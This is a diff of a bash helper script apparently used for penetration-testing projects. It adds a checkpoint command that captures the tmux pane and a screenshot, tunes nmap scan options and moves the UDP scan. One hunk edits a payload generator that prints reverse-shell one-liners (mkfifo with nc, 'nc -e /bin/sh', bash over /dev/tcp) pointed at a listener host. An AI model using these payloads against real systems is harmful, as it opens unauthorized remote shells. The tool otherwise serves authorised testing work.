@@ -39,7 +39,7 @@ Usage:
   link <name>                             Link existing project to ~/current
   list                                    List projects (* = current)
   edit                                    Open current project in editor
-  shot                                    Flameshot → assets/ + link in notes.md
+  check                                   Captures current enviro → logs/checkpoints/
   archive                                 Zip current project → archive/
   ip                                      Show VPN IP (tun0 fallback eth0)
   host <ip> <hostname>                    Add/update /etc/hosts entry
@@ -47,8 +47,8 @@ Usage:
   scope <ip/range>                        Append to scope.txt
   note <text>                             Append timestamped line to notes.md
   tmux                                    Launch pre-configured tmux layout
-  cap                                     Save visible pane to logs/term/
-  hist                                    Save full scrollback to logs/term/
+  cap                                     Save visible pane → logs/term/
+  hist                                    Save full scrollback → logs/term/
   scan [--udp] <ip> [name]                Deep nmap + smart follow-ups
   webenum <host:port|url> [flags]         Run web discovery tools (standalone)
   sync <ip>                               Sync time to DC, otherwise set-ntp true
@@ -154,7 +154,7 @@ init_generic() {
     if [[ "$mode" == "pen" ]]; then
       msg_err "Base template not found, falling back to standard structure."
     fi
-    mkdir -p "$proj"/{logs/{term,nmap},assets,tmp,loot}
+    mkdir -p "$proj"/{logs/{term,nmap},assets/screenshots,tmp,loot}
     ensure_file "$proj/scope.txt"
     ensure_file "$proj/notes.md" "# Notes"
   fi
@@ -198,7 +198,7 @@ archive_project() {
   local zipfile="$ARCHIVE_DIR/${name}_${ts}.zip"
 
   msg_info "Creating archive → $zipfile"
-  if (cd "$BASE_DIR" && zip -s 20m -r -q "$zipfile" "$name" -x "*tmp*" "*.obsidian*" "*.trash*"); then
+  if (cd "$BASE_DIR" && zip -r -q "$zipfile" "$name" -x "*tmp*" "*.obsidian*" "*.trash*"); then
     msg_ok "Archive created: $zipfile"
   else
     msg_err "Zip failed – aborting"
@@ -206,7 +206,7 @@ archive_project() {
   fi
 }
 
-# ---- Editors and Screenshots
+# ---- Editors ----
 
 open_editor() {
   require_current_project
@@ -219,22 +219,6 @@ open_editor() {
   else
     msg_err "No supported GUI editor found"
   fi
-}
-
-take_screenshot() {
-  require_current_project
-  command -v "$SCREENSHOT_TOOL" >/dev/null || { msg_err "$SCREENSHOT_TOOL not installed"; exit 1; }
-
-  local dir="$CURRENT_PROJECT/assets/screenshots"
-  mkdir -p "$dir"
-  local file="$dir/$(date +%Y%m%d-%H%M%S).png"
-  local rel="assets/screenshots/$(basename "$file")"
-
-  "$SCREENSHOT_TOOL" gui -p "$file" || { msg_info "Flameshot canceled"; return; }
-
-  echo -e "\n![screenshot]($rel)" >> "$CURRENT_PROJECT/notes.md"
-  msg_ok "Screenshot saved → $file"
-  msg_ok "Linked in notes.md"
 }
 
 # ---- Tmux Helpers ----
@@ -283,6 +267,34 @@ capture_pane() {
   local out="$dir/${fn}${ts}_pane.txt"
   tmux capture-pane -p | strip_ansi > "$out"
   msg_ok "Pane captured → $out"
+}
+
+# Takes a snapshot of current working enviroment
+take_checkpoint() {
+  require_current_project
+  ensure_in_tmux
+  
+  local text="${*:-}"
+  local ts=$(date +%m-%d-%H%M%S)
+  [[ -z "$text" ]] && { msg_err "Note text required"; exit 1; }
+  echo -e "\n- **$ts**: $text" >> "$CURRENT_PROJECT/notes.md"
+  msg_ok "Note added"
+
+  read -r -p "Enter checkpoint name: " fn
+  local dir="$CURRENT_PROJECT/logs/checkpoints/"
+  local out="$dir/${ts}-${fn}"
+  local rel="logs/checkpoints/${ts}-${fn}"
+  mkdir -p "$dir"
+  
+  tmux capture-pane -p | strip_ansi > "${out}.txt"
+  msg_ok "Pane captured"
+
+  command -v "$SCREENSHOT_TOOL" >/dev/null || { msg_err "$SCREENSHOT_TOOL not installed"; exit 1; }
+  "$SCREENSHOT_TOOL" full -p "${out}.png" > /dev/null 2>&1 || { msg_info "Flameshot canceled"; return; }
+  msg_ok "Screenshot saved"
+  
+  echo -e "- Checkpoint ${fn}: [Term Capture](${rel}.txt) ![screenshot](${rel}.png)" >> "$CURRENT_PROJECT/notes.md"
+  msg_ok "Checkpoint → $rel"
 }
 
 # Stripped scroll-back
@@ -373,7 +385,7 @@ sync_time() {
   fi
 }
 
-# --- Recon Functions ---
+# ---- Recon Functions ----
 
 scan_target() {
   require_current_project
@@ -404,9 +416,9 @@ scan_target() {
   mkdir -p "$proj/logs/$log_name"
   mkdir -p "$log_dir"
   
-  # --- TCP Fast Scan ---
+  # TCP Fast Scan
   msg_info "Starting Fast TCP Scan on $ip..."
-  run_cmd nmap -Pn -v -p- -oG "$log_dir/$log_name.gnmap" "$ip" # > /dev/null
+  run_cmd nmap -Pn -v -p- --max-retries 1 --min-rate 500 -oG "$log_dir/$log_name.gnmap" "$ip" # > /dev/null
 
   # Parse the ports
   local ports
@@ -419,14 +431,22 @@ scan_target() {
 
   msg_ok "Open TCP Ports: $ports"
 
-  # --- TCP Deep Scan ---
+  # TCP Deep Scan
   msg_info "Starting Version/Script Scan on active ports..."
-  run_cmd nmap -Pn -n -sCV -p "$ports" -oN "$log_dir/$log_name" "$ip"
+  run_cmd nmap -Pn -n -sCV -p "$ports" -oN "$log_dir/$log_name.nmap" "$ip"
 
   local target_url="http://$ip"
   local redirect_url=""
   if [[ -f "$log_dir/detailed.nmap" ]]; then
     redirect_url=$(grep -oP 'Did not follow redirect to \Khttps?://[^/\s]+' "$log_dir/$log_name.nmap" | head -n 1 || true)
+  fi
+
+  # UDP Scan
+  if (( udp == 1 )); then
+    msg_info "UDP Scan requested. Prompting for sudo..."
+    msg_info '[*] Starting UDP Top 100...'
+    run_cmd sudo nmap -v -Pn -sU --top-ports 100 -v -oN "$log_dir/""$log_name""_upd-100.nmap" "$ip"
+    msg_ok '[+] UDP Done'
   fi
 
   # --- Prompt Actions ---
@@ -470,16 +490,9 @@ scan_target() {
     msg_ok "Web detected!"
     run_web_enum "$target_url"
   fi
-
-  # UDP Scan
-  if (( udp == 1 )); then
-    msg_info "UDP Scan requested. Prompting for sudo..."
-    msg_info '[*] Starting UDP Top 100...'
-    run_cmd sudo nmap -v -Pn -sU --top-ports 100 -v -oN "$log_dir/""$log_name""_udp" "$ip"
-    msg_ok '[+] UDP Done'
-  fi
 }
 
+# ---- Web Checks ----
 run_web_enum() {
   require_current_project
   local target=""
@@ -651,14 +664,14 @@ EOF
 
   local payload=""
   case "$type" in
-    nc)
-      echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc $lhost $lport >/tmp/f"
+    nc-trad)
+      payload="rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc $lhost $lport >/tmp/f"
       ;;
     nc-openbsd)
       payload="nc -e /bin/sh $lhost $lport"
       ;;
     bash)
-      payload="Shell: bash -i >& /dev/tcp/$lhost/$lport 0>&1"
+      payload="bash -i >& /dev/tcp/$lhost/$lport 0>&1"
       ;;
     bash-web)  
       payload="bash -c 'bash -i >& /dev/tcp/$lhost/$lport 0>&1';"
@@ -762,13 +775,13 @@ main() {
     link)     link_project  "$@" ;;
     list)     list_projects     ;;
     edit)     open_editor       ;;
-    shot)     take_screenshot   ;;
     archive)  archive_project   ;;
     ip)       get_vpn_ip        ;;
     host)     add_host_entry "$@" ;;
     serve)    start_http_server "$@" ;;
     scope)    add_scope_item "$@" ;;
     note)     quick_note    "$@" ;;
+    check)    take_checkpoint "$@" ;;
     tmux)     launch_tmux_session ;;
     cap)      capture_pane      ;;
     hist)     capture_history   ;;
